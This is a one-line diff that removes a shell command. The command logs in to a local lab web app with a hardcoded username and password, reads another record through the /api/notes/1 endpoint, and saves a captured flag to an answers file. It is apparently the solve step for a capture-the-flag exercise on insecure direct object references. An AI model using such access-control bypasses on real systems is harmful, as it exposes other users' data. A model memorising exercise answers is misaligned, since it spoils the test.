@@ -1,1 +1,0 @@
-cd ~/work && P=chai4ever && curl -s -c /tmp/jar -d username=priya -d "password=$P" http://127.0.0.1:8080/login >/dev/null && curl -s -b /tmp/jar http://127.0.0.1:8080/api/notes/1 | grep -o "FLAG{[^}]*}" > answers/idor-flag.txt
